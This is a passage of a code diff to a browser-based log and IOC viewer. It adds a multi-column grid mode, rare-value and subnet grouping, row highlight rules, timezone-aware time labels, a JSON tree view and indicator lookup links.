         it.appendChild(cb); it.appendChild(el('span', 'nm', x.name));
         it.appendChild(el('span', 'c', fmt(filled[x.name]) + ' filled'));
-        it.title = dis ? 'Limit of ' + MAX_PIVOT + ' fields reached: untick one first' : x.name;
+        it.title = dis ? 'Limit of ' + MAXF + ' fields reached: untick one first' : x.name;
         frag.appendChild(it);
       });
       list.appendChild(frag);
@@ -3029,16 +3825,13 @@ THE SOFTWARE.
     function toggle(n) {
       var i = PV.sel.indexOf(n);
       if (i !== -1) PV.sel.splice(i, 1);
-      else if (PV.sel.length < MAX_PIVOT) PV.sel.push(n);
-      else { toast('Up to ' + MAX_PIVOT + ' pivot fields: untick one first', true); return; }
+      else if (PV.sel.length < MAXF) PV.sel.push(n);
+      else { toast('Up to ' + MAXF + ' ' + opts.what + 's: untick one first', true); return; }
       var st = list.scrollTop; drawChips(); drawList(); list.scrollTop = st;
     }
     function doApply() {
       if (!PV || !PV.sel.length) return;
-      var changed = PV.sel.join('\n') !== S.pivotFields.join('\n');
-      S.pivotFields = PV.sel.slice(); hidePivotPicker();
-      if (changed) pivotChanged();
-      var b = $('pivotAdd'); if (b) b.focus();
+      var sel = PV.sel.slice(); hidePivotPicker(); opts.onApply(sel);
     }
     list.addEventListener('mousedown', function (e) { if (e.target.closest('.pv-it')) e.preventDefault(); });
     list.addEventListener('click', function (e) {
@@ -3059,7 +3852,7 @@ THE SOFTWARE.
     clr.addEventListener('click', function () { PV.sel = []; drawChips(); drawList(); inp.focus(); });
     cancel.addEventListener('click', hidePivotPicker);
     apply.addEventListener('click', doApply);
-    menu.appendChild(el('div', 'muted', 'Click or Enter ticks a field. Ctrl+Enter or Apply pivots on the ticked fields, in the order shown above. Double-click a field to tick it and apply.'));
+    menu.appendChild(el('div', 'muted', 'Click or Enter ticks a field. Ctrl+Enter or Apply uses the ticked fields, in the order shown above. Double-click a field to tick it and apply.'));
     menu.lastChild.style.fontSize = '11.5px';
     drawChips(); drawList();
     menu.hidden = false;
@@ -3073,7 +3866,9 @@ THE SOFTWARE.
   function rebuildView() {
     var f = S.field;
     if (!f) { S.view = []; S.viewErr = null; return; }
-    var r = C.listEntries(S.model, f, { mode: S.mode, pivotFields: S.pivotFields, mask: S.mask, search: S.search, regex: S.regex, sortKey: S.sortKey, sortDir: S.sortDir });
+    var r = S.mode === 'grid' ? C.gridEntries(S.model, S.gridCols, { mask: S.mask, search: S.search, regex: S.regex, sortKey: S.sortKey, sortDir: S.sortDir })
+      : C.listEntries(S.model, f, { mode: S.mode, pivotFields: S.pivotFields, mask: S.mask, search: S.search, regex: S.regex, sortKey: S.sortKey, sortDir: S.sortDir,
+          maxRows: S.rare.on && S.mode !== 'all' ? S.rare.n : 0, subnet: subnetActive() ? S.subnet : 0 });
     S.view = r.items; S.viewErr = r.error;
   }
 
@@ -3082,13 +3877,20 @@ THE SOFTWARE.
     var ACT = { k: 'act', w: S.mode === 'pivot' ? '64px' : '148px' };
     if (S.mode === 'all') {
       c.push({ k: 'chk', w: '34px' }, { k: 'r', label: 'Row', w: '72px', num: 1, sort: 'row' });
-      if (t) c.push({ k: 't', label: 'Time (UTC)', w: '150px', sort: 'time', cls: 'tm' });
+      if (t) c.push({ k: 't', label: 'Time (' + C.tzLabel() + ')', w: '150px', sort: 'time', cls: 'tm' });
       c.push({ k: 'v', label: 'Value', w: 'minmax(0,1fr)', sort: 'value', cls: 'val' }, ACT);
     } else if (S.mode === 'dedup') {
       c.push({ k: 'chk', w: '34px' }, { k: 'c', label: 'Count', w: '72px', num: 1, sort: 'count', title: 'Occurrences (a value repeated inside one row counts each time)' },
         { k: 'n', label: 'Rows', w: '64px', num: 1, sort: 'rows', title: 'Rows that contain the value' });
+      if (subnetActive()) c.push({ k: 'k', label: 'IPs', w: '56px', num: 1, title: 'Distinct IPs in the group' });
       if (t) c.push({ k: 'first', label: 'First seen', w: '150px', sort: 'first', cls: 'tm' }, { k: 'last', label: 'Last seen', w: '150px', sort: 'last', cls: 'tm' });
-      c.push({ k: 'v', label: 'Value', w: 'minmax(0,1fr)', sort: 'value', cls: 'val' }, ACT);
+      c.push({ k: 'v', label: subnetActive() ? 'Subnet / value' : 'Value', w: 'minmax(0,1fr)', sort: 'value', cls: 'val' }, ACT);
+    } else if (S.mode === 'grid') {
+      var left = 0;
+      c.push({ k: 'r', label: 'Row', w: '72px', num: 1, sort: 'row', stk: left }); left += 72;
+      if (t) { c.push({ k: 't', label: 'Time (' + C.tzLabel() + ')', w: '160px', sort: 'time', cls: 'tm', stk: left }); left += 160; }
+      S.gridCols.forEach(function (n, j) { c.push({ k: 'g', idx: j, label: n, w: 'minmax(160px,1fr)', sort: 'g' + j, cls: 'val', stk: j === 0 ? left : undefined }); });
+      c.push({ k: 'act', w: '40px' });
     } else {
       c.push({ k: 'c', label: 'Rows', w: '64px', num: 1, sort: 'count', title: 'Rows with this pair' });
       if (t) c.push({ k: 'first', label: 'First seen', w: '150px', sort: 'first', cls: 'tm' }, { k: 'last', label: 'Last seen', w: '150px', sort: 'last', cls: 'tm' });
@@ -3108,11 +3910,19 @@ THE SOFTWARE.
       : f.json === 'array' ? (S.model.source && S.model.source.kind === 'json' ? 'Array: elements listed separately' : 'JSON array column: elements listed separately; original text in "' + f.name + ' (raw)"')
       : f.json ? 'JSON column (original text); subfields are listed under it'
       : S.model.source && S.model.source.kind === 'json' ? 'Field' : 'Column';
-    $('btnAll').classList.toggle('on', S.mode === 'all'); $('btnDedup').classList.toggle('on', S.mode === 'dedup'); $('btnPivot').classList.toggle('on', S.mode === 'pivot');
-    $('pivotWrap').hidden = S.mode !== 'pivot';
+    $('btnAll').classList.toggle('on', S.mode === 'all'); $('btnDedup').classList.toggle('on', S.mode === 'dedup'); $('btnPivot').classList.toggle('on', S.mode === 'pivot'); $('btnGrid').classList.toggle('on', S.mode === 'grid');
+    $('pivotWrap').hidden = S.mode !== 'pivot'; $('gridWrap').hidden = S.mode !== 'grid';
+    $('rareWrap').hidden = !(S.mode === 'dedup' || S.mode === 'pivot'); $('rareOn').checked = S.rare.on; $('rareN').value = S.rare.n;
+    $('subnetWrap').hidden = !(S.mode === 'dedup' && f && f.ioc === 'IP'); $('subnetSel').value = String(S.subnet);
+    $('btnCopyAll').textContent = S.mode === 'grid' ? 'Copy all visible rows' : 'Copy all visible values';
     if (S.mode === 'pivot') renderPivotControls();
+    if (S.mode === 'grid' && f) renderGridControls();
+    $('viewer').classList.toggle('grid', S.mode === 'grid');
     S.cols = f ? columnsFor() : [];
     $('viewer').style.setProperty('--cols', S.cols.map(function (c) { return c.w; }).join(' '));
+    $('viewer').style.setProperty('--gridw', S.mode === 'grid' ? S.cols.reduce(function (a, c) { var m = /(\d+)px/.exec(c.w); return a + (m ? +m[1] : 0); }, 0) + 'px' : 'auto');
+    if (S.mode !== 'grid') $('vbody').scrollLeft = 0;
+    syncGridScroll();
     rebuildView();
     S.sel = -1;
     renderSummary(); renderSelBar(); renderHead(); renderRows(); renderDetail();
@@ -3124,22 +3934,30 @@ THE SOFTWARE.
     var st = fieldStats(S.field), empty = totalRows() - st.filled;
     function b(t) { s.appendChild(el('b', '', t)); }
     function tx(t) { s.appendChild(document.createTextNode(t)); }
-    b(fmt(S.view.length)); tx(S.mode === 'pivot' ? ' combinations shown / ' : ' values shown / ');
-    b(fmt(st.distinct)); tx(' distinct / ');
-    b(fmt(empty)); tx(' row' + (empty === 1 ? '' : 's') + ' where the field is empty');
+    if (S.mode === 'grid') { b(fmt(S.view.length)); tx(' rows shown / '); b(fmt(S.gridCols.length)); tx(' column' + (S.gridCols.length === 1 ? '' : 's')); }
+    else {
+      b(fmt(S.view.length)); tx((S.mode === 'pivot' ? ' combination' : subnetActive() ? ' group' : ' value') + (S.view.length === 1 ? '' : 's') + ' shown / ');
+      b(fmt(st.distinct)); tx(' distinct / ');
+      b(fmt(empty)); tx(' row' + (empty === 1 ? '' : 's') + ' where the field is empty');
+    }
     if (S.mask) tx('   (within the ' + plural(S.maskN, 'filtered row') + ')');
+    if (S.rare.on && (S.mode === 'dedup' || S.mode === 'pivot')) { tx('   '); s.appendChild(el('span', 'rarenote', 'Rare only: in at most ' + plural(S.rare.n, 'row'))); }
+    var hb = el('button', 'linkbtn sumhl', S.hl.length ? 'Highlight rules (' + S.hl.length + ')…' : 'Highlight rules…'); hb.type = 'button';
+    hb.title = 'Color rows by field values, for example action = failure in red';
+    hb.addEventListener('click', function () { openHighlightManager(); });
+    s.appendChild(hb);
     if (S.viewErr) { tx('   '); s.appendChild(el('span', 'err', S.viewErr)); }
     $('valSearch').classList.toggle('bad', !!S.viewErr);
   }
 
   function renderSelBar() {
     var n = S.checked.size;
-    $('selBar').hidden = !n || S.mode === 'pivot';
+    $('selBar').hidden = !n || S.mode === 'pivot' || S.mode === 'grid';
     $('selCount').textContent = plural(n, 'value') + ' ticked';
   }
 
   function currentSort() {
-    var key = S.sortKey || (S.mode === 'all' ? 'row' : 'count');
+    var key = S.sortKey || (S.mode === 'all' || S.mode === 'grid' ? 'row' : 'count');
     var dir = S.sortDir || ((key === 'count' || key === 'rows' || key === 'last') ? -1 : 1);
     return { key: key, dir: dir };
   }
@@ -3148,7 +3966,7 @@ THE SOFTWARE.
     var h = $('thead'); h.textContent = '';
     var cs = currentSort();
     S.cols.forEach(function (c) {
-      var d = el('div', 'th' + (c.num ? ' num' : '') + (c.k === 'chk' ? ' ck' : ''));
+      var d = el('div', 'th' + (c.num ? ' num' : '') + (c.k === 'chk' ? ' ck' : '') + (c.stk !== undefined ? ' stk' : ''));
       if (c.k === 'chk') {
         var cb = el('input'); cb.type = 'checkbox'; cb.id = 'chkAll'; cb.title = 'Tick or untick every visible value';
         cb.checked = S.view.length > 0 && S.view.every(function (it) { return S.checked.has(it.v); });
@@ -3159,7 +3977,8 @@ THE SOFTWARE.
         d.title = (c.title ? c.title + '. ' : '') + 'Click to sort';
       }
       d.appendChild(document.createTextNode(c.label || ''));
-      if (c.sort && cs.key === c.sort) d.appendChild(el('span', 'arr', (c.sort === 'value' || /^b\d$/.test(c.sort)) ? (cs.dir === 1 ? ' A→Z' : ' Z→A') : (cs.dir === 1 ? ' ▲' : ' ▼')));
+      if (c.label && c.k === 'g') d.title = c.label + '. Click to sort';
+      if (c.sort && cs.key === c.sort) d.appendChild(el('span', 'arr', (c.sort === 'value' || /^[bg]\d+$/.test(c.sort)) ? (cs.dir === 1 ? ' A→Z' : ' Z→A') : (cs.dir === 1 ? ' ▲' : ' ▼')));
       h.appendChild(d);
     });
   }
@@ -3188,6 +4007,8 @@ THE SOFTWARE.
       case 'last': return C.fmtTime(it.last);
       case 'v': return oneLine(it.v);
       case 'b': return it.bs[c.idx] === null ? '(empty)' : oneLine(it.bs[c.idx]);
+      case 'g': return it.cells[c.idx] === null ? '' : oneLine(it.cells[c.idx]);
+      case 'k': return fmt(it.k);
     }
     return '';
   }
@@ -3195,10 +4016,11 @@ THE SOFTWARE.
   function renderRows() {
     var body = $('vbody'), rowsEl = $('vrows'), n = S.view.length;
     $('vspacer').style.height = (n * ROW_H) + 'px';
+    $('vspacer').style.width = S.mode === 'grid' ? 'var(--gridw)' : '';
     rowsEl.textContent = '';
     if (!n) {
       rowsEl.style.transform = '';
-      if (S.field) rowsEl.appendChild(el('div', 'noresults', S.mode === 'pivot' && !S.pivotFields.length ? 'Pick a field to pair with.' : S.search ? 'No values match the search.' : 'This field has no values' + (S.mask ? ' in the filtered rows.' : '.')));
+      if (S.field) rowsEl.appendChild(el('div', 'noresults', S.mode === 'pivot' && !S.pivotFields.length ? 'Pick a field to pair with.' : S.search ? (S.mode === 'grid' ? 'No rows match the search.' : 'No values match the search.') : S.rare.on && S.mode !== 'all' && S.mode !== 'grid' ? 'No values are that rare. Raise the row limit.' : 'This field has no values' + (S.mask ? ' in the filtered rows.' : '.')));
       return;
     }
     var top = body.scrollTop, hgt = body.clientHeight || 600;
@@ -3207,13 +4029,16 @@ THE SOFTWARE.
     rowsEl.style.transform = 'translateY(' + (start * ROW_H) + 'px)';
     var frag = document.createDocumentFragment();
     for (var i = start; i < end; i++) {
-      var it = S.view[i], checked = S.mode !== 'pivot' && S.checked.has(it.v);
-      var r = el('div', 'vr' + (i === S.sel ? ' sel' : '') + (checked ? ' chk' : '')); r.dataset.i = i;
+      var it = S.view[i], checked = S.mode !== 'pivot' && S.mode !== 'grid' && S.checked.has(it.v), hk = rowHl(it), hr = hk ? S.hl[hk - 1] : null;
+      var r = el('div', 'vr' + (i === S.sel ? ' sel' : '') + (checked ? ' chk' : '') + (hr ? ' hl hlc-' + (C.HL_COLORS.indexOf(hr.color) !== -1 ? hr.color : 'red') : '')); r.dataset.i = i;
       for (var k = 0; k < S.cols.length; k++) {
         var c = S.cols[k];
         if (c.k === 'chk') {
           var sp = el('span', 'ck'), cb = el('input'); cb.type = 'checkbox'; cb.dataset.act = 'check'; cb.checked = checked; cb.title = 'Tick to filter, exclude, copy or query several values at once';
           sp.appendChild(cb); r.appendChild(sp); continue;
+        }
+        if (c.k === 'act' && S.mode === 'grid') {
+          var ga = el('span', 'act'); ga.appendChild(iconBtn('copy', ICON.copy, 'Copy this row (tab-separated)')); r.appendChild(ga); continue;
         }
         if (c.k === 'act') {
           var a = el('span', 'act');
@@ -3228,9 +4053,11 @@ THE SOFTWARE.
           }
           r.appendChild(a); continue;
         }
-        var s = el('span', (c.num ? 'num' : '') + (c.cls ? ' ' + c.cls : '') + (c.k === 'b' && it.bs[c.idx] === null ? ' empty' : ''), cellText(c, it));
-        if (c.k === 'v') s.title = it.v.length > 1500 ? it.v.slice(0, 1500) + '…' : it.v;
-        if (c.k === 'b' && it.bs[c.idx] !== null) { var bv = it.bs[c.idx]; s.title = c.label + ': ' + (bv.length > 1500 ? bv.slice(0, 1500) + '…' : bv); }
+        var s = el('span', (c.num ? 'num' : '') + (c.cls ? ' ' + c.cls : '') + (c.k === 'b' && it.bs[c.idx] === null ? ' empty' : '') + (c.stk !== undefined ? ' stk' : ''), cellText(c, it));
+        if (c.stk !== undefined) s.style.left = c.stk + 'px';
+        if (c.k === 'g' && it.cells[c.idx] !== null) { var gv = it.cells[c.idx], gx = C.explain(c.label, gv); s.title = c.label + ': ' + (gv.length > 1500 ? gv.slice(0, 1500) + '…' : gv) + (gx.length ? '\n\n' + gx.join('\n') : ''); }
+        if (c.k === 'v') { s.title = it.v.length > 1500 ? it.v.slice(0, 1500) + '…' : it.v; if (!it.vals) addExplain(s, S.field.name, it.v); }
+        if (c.k === 'b' && it.bs[c.idx] !== null) { var bv = it.bs[c.idx]; s.title = c.label + ': ' + (bv.length > 1500 ? bv.slice(0, 1500) + '…' : bv); addExplain(s, S.pivotFields[c.idx], bv); }
         r.appendChild(s);
       }
       frag.appendChild(r);
@@ -3255,6 +4082,8 @@ THE SOFTWARE.
     });
   }
   function filterItem(it, exclude) {
+    if (S.mode === 'grid') return;
+    if (it.vals) { addFilter(S.field.name, it.vals, exclude); return; }
     if (S.mode === 'pivot') {
       var fs = [{ field: S.field.name, values: [it.v], exclude: false }];
       it.bs.forEach(function (x, j) { if (x !== null && S.pivotFields[j]) fs.push({ field: S.pivotFields[j], values: [x], exclude: false }); });
@@ -3306,22 +4135,22 @@ THE SOFTWARE.
     else if (e.key === 'Home') i = 0;
     else if (e.key === 'End') i = n - 1;
     else if ((e.ctrlKey || e.metaKey) && e.key.toLowerCase() === 'c' && S.sel >= 0 && !String(window.getSelection())) { e.preventDefault(); copyItem(S.sel); return; }
-    else if (e.key === 'Enter' && S.sel >= 0) { filterItem(S.view[S.sel], false); return; }
+    else if (e.key === 'Enter' && S.sel >= 0) { if (S.mode !== 'grid') filterItem(S.view[S.sel], false); return; }
     else if ((e.key === 't' || e.key === 'T') && !e.ctrlKey && !e.metaKey && S.sel >= 0) { e.preventDefault(); showTimeMenu($('dTime')); return; }
-    else if (e.key === ' ' && S.sel >= 0 && S.mode !== 'pivot') { e.preventDefault(); var v = S.view[S.sel].v; toggleCheck(v, !S.checked.has(v)); return; }
+    else if (e.key === ' ' && S.sel >= 0 && S.mode !== 'pivot' && S.mode !== 'grid') { e.preventDefault(); var v = S.view[S.sel].v; toggleCheck(v, !S.checked.has(v)); return; }
     else return;
     e.preventDefault();
     select(Math.max(0, Math.min(n - 1, i)), true);
   });
 
   // ---------- selection bar
-  $('selFilter').addEventListener('click', function () { addFilter(S.field.name, Array.from(S.checked), false); });
-  $('selExclude').addEventListener('click', function () { addFilter(S.field.name, Array.from(S.checked), true); });
+  $('selFilter').addEventListener('click', function () { addFilter(S.field.name, expandValues(Array.from(S.checked)), false); });
+  $('selExclude').addEventListener('click', function () { addFilter(S.field.name, expandValues(Array.from(S.checked)), true); });
   $('selCopy').addEventListener('click', function () {
     var btn = this, vals = Array.from(S.checked);
     copyOut(vals.join('\r\n')).then(function (ok) { if (ok) flashButton(btn, 'Copied ' + fmt(vals.length) + ' ✓'); else toast('Copy failed', true); });
   });
-  $('selQuery').addEventListener('click', function (e) { e.stopPropagation(); showQueryMenu(this, queryField(S.field), Array.from(S.checked)); });
+  $('selQuery').addEventListener('click', function (e) { e.stopPropagation(); showQueryMenu(this, queryField(S.field), expandValues(Array.from(S.checked))); });
   $('selClear').addEventListener('click', function () { S.checked = new Set(); renderSelBar(); renderHead(); renderRows(); });
 
   // ---------- query menu
@@ -3372,12 +4201,12 @@ THE SOFTWARE.
     if (!r) { pv.textContent = 'Enter a number.'; $('tmApply').disabled = true; return; }
     var rt = S.model.rowTime, n = 0;
     for (var i = 0; i < rt.length; i++) { var t = rt[i]; if (t >= r.from && t <= r.to && (!TW.other || TW.other[i])) n++; }
-    pv.textContent = C.fmtTime(r.from) + ' to ' + C.fmtTime(r.to) + ' UTC: ' + plural(n, 'row') + (TW.other ? ' (with your other filters)' : '');
+    pv.textContent = C.fmtTime(r.from) + ' to ' + C.fmtTime(r.to) + ' ' + C.tzLabel() + ': ' + plural(n, 'row') + (TW.other ? ' (with your other filters)' : '');
     $('tmApply').disabled = false;
   }
   function itemTimeRange(it) {
     if (!it || !hasTime()) return null;
-    if (S.mode === 'all') return it.t === it.t ? { from: it.t, to: it.t, label: 'row ' + fmt(it.r) } : null;
+    if (S.mode === 'all' || S.mode === 'grid') return it.t === it.t ? { from: it.t, to: it.t, label: 'row ' + fmt(it.r) } : null;
     return it.first === it.first ? { from: it.first, to: it.last, label: (it.first === it.last ? 'when ' : 'first to last seen of ') + clip(it.v, 40) } : null;
   }
   function showTimeMenu(anchor) {
@@ -3385,7 +4214,7 @@ THE SOFTWARE.
     if (!rg) { toast(hasTime() ? 'This row has no readable time' : 'Pick a Time field first', true); return; }
     TW.from0 = rg.from; TW.to0 = rg.to; TW.label = rg.label;
     TW.other = C.buildMask(S.model, S.filters.filter(function (f) { return !f.time; }));
-    $('tmTitle').textContent = 'Time window around ' + rg.label + ' (' + C.fmtTime(rg.from) + (rg.to !== rg.from ? ' to ' + C.fmtTime(rg.to) : '') + ' UTC)';
+    $('tmTitle').textContent = 'Time window around ' + rg.label + ' (' + C.fmtTime(rg.from) + (rg.to !== rg.from ? ' to ' + C.fmtTime(rg.to) : '') + ' ' + C.tzLabel() + ')';
     var saved = (load('tw') || '').split('|');
     if (saved.length === 3) { $('tmDir').value = saved[0]; $('tmAmt').value = saved[1]; $('tmUnit').value = saved[2]; }
     hideQueryMenu();
@@ -3415,66 +4244,316 @@ THE SOFTWARE.
   $('dTime').addEventListener('click', function (e) { e.stopPropagation(); showTimeMenu(this); });
 
   // ---------- detail
-  function renderDetail() {
-    var it = S.view[S.sel], body = $('dBody'), pv = S.mode === 'pivot';
-    var has = !!it;
-    ['dCopy', 'dQuery', 'dFilter', 'dExclude', 'dRegex'].forEach(function (id) { $(id).disabled = !has; });
-    $('dTime').hidden = !hasTime(); $('dTime').disabled = !itemTimeRange(it);
-    $('dTime').title = S.mode === 'all' ? 'Filter to rows within a time range before and after this row (T)' : 'Filter to rows within a time range around when this value was first and last seen (T)';
-    $('dRow').hidden = S.mode !== 'all'; $('dRow').disabled = !has;
-    $('dExclude').hidden = pv;
-    $('dFilter').textContent = pv ? 'Filter to this combination' : 'Filter to this';
+  function itemKey(it) { return it ? S.mode + '|' + (it.r || '') + '|' + it.v : ''; }
+  function lookupBtn(lk) {
+    var b = el('button', 'btn', lk.site + ' ↗'); b.type = 'button';
+    b.title = 'Open ' + lk.site + ' for ' + lk.target + ' in a new tab (sends this value to that site)';
+    b.addEventListener('click', function () { openLookup(lk); });
+    return b;
+  }
+  function iocChip(o) {
+    var chip = el('span', 'ioc');
+    chip.appendChild(el('span', 'ty', C.IOC_LABEL[o.type] + ((o.type === 'ipv4' || o.type === 'ipv6' || o.type === 'domain' || o.type === 'url') ? (o.public ? ' public' : o.type === 'ipv4' || o.type === 'ipv6' ? ' private' : ' internal') : '')));
+    var iv = el('span', 'iv', o.value); iv.title = o.value; chip.appendChild(iv);
+    C.lookupList(o).forEach(function (lk) { chip.appendChild(lookupBtn(lk)); });
+    return chip;
+  }
+  // IOC chips (with every lookup link) for the texts shown; "Any value" links for rawForAny.
+  function renderIocChips(texts, rawForAny) {
     var ioc = $('dIocs'); ioc.textContent = ''; ioc.hidden = true;
+    var list = [], seen = new Set();
+    texts.forEach(function (t) {
+      if (t === null || t === undefined) return;
+      C.extractIocs(String(t).slice(0, 200000)).forEach(function (o) { var k = o.type + '|' + o.value; if (!seen.has(k)) { seen.add(k); list.push(o); } });
+    });
+    list.sort(function (a, b) { return (C.lookupList(b).length ? 1 : 0) - (C.lookupList(a).length ? 1 : 0); });
+    var any = rawForAny !== null && rawForAny !== undefined ? C.lookupList(null, rawForAny) : [];
+    if (!list.length && !any.length) return;
+    ioc.hidden = false;
+    list.slice(0, 8).forEach(function (o) { ioc.appendChild(iocChip(o)); });
+    if (list.length > 8) ioc.appendChild(el('span', 'hint', '+' + (list.length - 8) + ' more (see IOCs)'));
+    if (any.length) {
+      var ch = el('span', 'ioc'); ch.appendChild(el('span', 'ty', 'Look up value'));
+      any.forEach(function (lk) { ch.appendChild(lookupBtn(lk)); });
+      ioc.appendChild(ch);
+    }
+    var mg = el('button', 'linkbtn', 'Lookup links…'); mg.type = 'button'; mg.title = 'Add your own lookup links (Shodan, GreyNoise, internal tools...)';
+    mg.addEventListener('click', function () { openLookupManager(); });
+    ioc.appendChild(mg);
+  }
+  // ---------- JSON tree
+  var JT_MAX = 4000;
+  function jtVal(v) {
+    if (v === null) return el('span', 'jb', 'null');
+    if (typeof v === 'string') return el('span', 'js', JSON.stringify(v));
+    if (typeof v === 'number') return el('span', 'jn', String(v));
+    if (typeof v === 'boolean') return el('span', 'jb', String(v));
+    return el('span', '', String(v));
+  }
+  function jtKey(parent, key, isIdx) { if (key === null) return; parent.appendChild(el('span', isIdx ? 'ji' : 'jk', isIdx ? key : JSON.stringify(key))); parent.appendChild(document.createTextNode(': ')); }
+  function jtNode(key, v, depth, budget, isIdx) {
+    budget.n++;
+    var isArr = Array.isArray(v), isObj = v !== null && typeof v === 'object';
+    if (!isObj || budget.n > JT_MAX) {
+      var line = el('div', 'jl'); jtKey(line, key, isIdx);
+      line.appendChild(isObj ? el('span', 'muted', isArr ? '[…]' : '{…}') : jtVal(v));
+      return line;
+    }
+    var keys = isArr ? v.map(function (x, i) { return i; }) : Object.keys(v);
+    var det = el('details', 'jd'); det.open = depth < 2 || (keys.length <= 4 && depth < 5);
+    var sum = el('summary'); jtKey(sum, key, isIdx);
+    sum.appendChild(el('span', 'jp', isArr ? '[' : '{'));
+    sum.appendChild(el('span', 'jc', isArr ? plural(keys.length, 'item') : plural(keys.length, 'key')));
+    det.appendChild(sum);
+    var kids = el('div', 'jkids');
+    for (var i = 0; i < keys.length && budget.n <= JT_MAX; i++) kids.appendChild(jtNode(isArr ? String(keys[i]) : keys[i], v[keys[i]], depth + 1, budget, isArr));
+    det.appendChild(kids);
+    det.appendChild(el('span', 'jp jend', isArr ? ']' : '}'));
+    return det;
+  }
+  function jsonTree(v) {
+    var budget = { n: 0 }, root = el('div', 'jt');
+    root.appendChild(jtNode(null, v, 0, budget, false));
+    if (budget.n > JT_MAX) root.appendChild(el('div', 'muted', 'Large value: only the first ' + fmt(JT_MAX) + ' entries are shown. Switch to Pretty or Raw to see all of it.'));
+    return root;
+  }
+  // ---------- explanations of codes
+  function explainPairs(pairs) {
+    var out = [], seen = new Set();
+    pairs.forEach(function (p) {
+      if (p[1] === null || p[1] === undefined) return;
+      C.explain(p[0], p[1]).forEach(function (x) { var k = p[0] + '|' + x; if (!seen.has(x)) { seen.add(x); out.push({ field: p[0], text: x }); } });
+    });
+    return out;
+  }
+  function addExplain(span, fieldName, v) {
+    var ex = C.explain(fieldName, v); if (!ex.length) return;
+    span.appendChild(el('span', 'ex', ex[0].replace(/^[^:]*:\s*/, '')));
+    span.title = (span.title ? span.title + '\n\n' : '') + ex.join('\n');
+  }
+
+  function renderDetail() {
+    var it = S.view[S.sel], body = $('dBody'), pv = S.mode === 'pivot', gr = S.mode === 'grid';
+    var has = !!it;
+    if (S.dec && S.dec.key !== itemKey(it)) S.dec = null;
+    ['dCopy', 'dQuery', 'dFilter', 'dExclude', 'dRegex', 'dDecode', 'dHl'].forEach(function (id) { $(id).disabled = !has; });
+    $('dTime').hidden = !hasTime(); $('dTime').disabled = !itemTimeRange(it);
+    $('dTime').title = S.mode === 'all' || gr ? 'Filter to rows within a time range before and after this row (T)' : 'Filter to rows within a time range around when this value was first and last seen (T)';
+    $('dRow').hidden = !(S.mode === 'all' || gr); $('dRow').disabled = !has;
+    $('dExclude').hidden = pv || gr; $('dFilter').hidden = gr; $('dQuery').hidden = gr; $('dRegex').hidden = gr; $('dHl').hidden = pv || gr;
+    $('dFilter').textContent = pv ? 'Filter to this combination' : 'Filter to this';
+    var exEl = $('dExplain'), bar = $('dDecBar');
+    exEl.textContent = ''; exEl.hidden = true; bar.textContent = ''; bar.hidden = true;
+    var wrapCls = $('dWrap').checked ? '' : ' nowrap';
+    $('dIocs').textContent = ''; $('dIocs').hidden = true;
     if (!has) {
       $('dTitle').textContent = 'No value selected'; $('dMeta').textContent = '';
       body.className = 'dbody muted'; body.textContent = 'Click a value to see it in full here. Double-click a value to copy it.';
       $('dPrettyWrap').hidden = true; return;
     }
-    var meta = [];
-    if (S.mode === 'all') { $('dTitle').textContent = 'Row ' + fmt(it.r); if (it.t === it.t) meta.push(C.fmtTime(it.t) + ' UTC'); }
-    else if (S.mode === 'dedup') { $('dTitle').textContent = 'Count ' + fmt(it.c) + ' · ' + plural(it.n, 'row'); }
+    var meta = [], tz = C.tzLabel();
+    if (S.mode === 'all' || gr) { $('dTitle').textContent = 'Row ' + fmt(it.r); if (it.t === it.t) meta.push(C.fmtTime(it.t) + ' ' + tz); }
+    else if (S.mode === 'dedup') { $('dTitle').textContent = 'Count ' + fmt(it.c) + ' · ' + plural(it.n, 'row') + (it.vals ? ' · ' + plural(it.k, 'IP') : ''); }
     else $('dTitle').textContent = plural(it.c, 'row') + ' with this combination';
-    if (S.mode !== 'all' && it.first === it.first) meta.push('first ' + C.fmtTime(it.first) + ', last ' + C.fmtTime(it.last) + ' UTC');
-    meta.push(fmt(it.v.length) + ' characters' + (/[\r\n]/.test(it.v) ? ', multi-line' : ''));
+    if (S.mode !== 'all' && !gr && it.first === it.first) meta.push('first ' + C.fmtTime(it.first) + ', last ' + C.fmtTime(it.last) + ' ' + tz);
+    if (!gr) meta.push(fmt(it.v.length) + ' characters' + (/[\r\n]/.test(it.v) ? ', multi-line' : ''));
     $('dMeta').textContent = meta.join(' · ');
-    body.className = 'dbody';
+    body.className = 'dbody' + wrapCls;
+    $('dPrettyWrap').hidden = true;
+    var pairs = [], texts = [], anyRaw = null;
     if (pv) {
-      $('dPrettyWrap').hidden = true;
-      body.textContent = [S.field.name + ':\n' + it.v].concat(S.pivotFields.map(function (n, j) { return n + ':\n' + (it.bs[j] === null ? '(empty)' : it.bs[j]); })).join('\n\n');
+      pairs = [[S.field.name, it.v]].concat(S.pivotFields.map(function (n, j) { return [n, it.bs[j]]; }));
+      texts = pairs.map(function (p) { return p[1]; });
+      body.textContent = pairs.map(function (p) { return p[0] + ':\n' + (p[1] === null ? '(empty)' : p[1]); }).join('\n\n');
+    } else if (gr) {
+      pairs = S.gridCols.map(function (n, j) { return [n, it.cells[j]]; });
+      texts = it.cells;
+      body.textContent = pairs.map(function (p) { return p[0] + ':\n' + (p[1] === null ? '(empty)' : p[1]); }).join('\n\n');
+    } else if (it.vals) {
+      texts = it.vals.slice(0, 50);
+      body.textContent = it.v + '\n\n' + plural(it.k, 'IP') + ' in this group:\n' + it.vals.slice(0, 500).join('\n') + (it.vals.length > 500 ? '\n…and ' + fmt(it.vals.length - 500) + ' more' : '');
     } else {
-      var t = it.v.trim(), parsed = C.looksJson(t) ? C.tryParse(t) : C.FAIL;
+      pairs = [[S.field.name, it.v]]; texts = [it.v]; anyRaw = it.v;
+      var t = it.v.trim(), parsed = C.looksJson(t) ? C.tryParse(t) : C.FAIL, view = $('dView').value;
       $('dPrettyWrap').hidden = parsed === C.FAIL;
-      body.textContent = (parsed !== C.FAIL && $('dPretty').checked) ? JSON.stringify(parsed, null, 2) : it.v;
+      if (parsed !== C.FAIL && view === 'tree') { body.textContent = ''; body.appendChild(jsonTree(parsed)); }
+      else body.textContent = (parsed !== C.FAIL && view === 'pretty') ? JSON.stringify(parsed, null, 2) : it.v;
     }
-    // IOCs found in the selected value(s)
-    var list = C.extractIocs(it.v);
-    if (pv) it.bs.forEach(function (x) { if (x !== null) list = list.concat(C.extractIocs(x)); });
-    var seen = new Set();
-    list = list.filter(function (o) { var k = o.type + '|' + o.value; if (seen.has(k)) return false; seen.add(k); return true; });
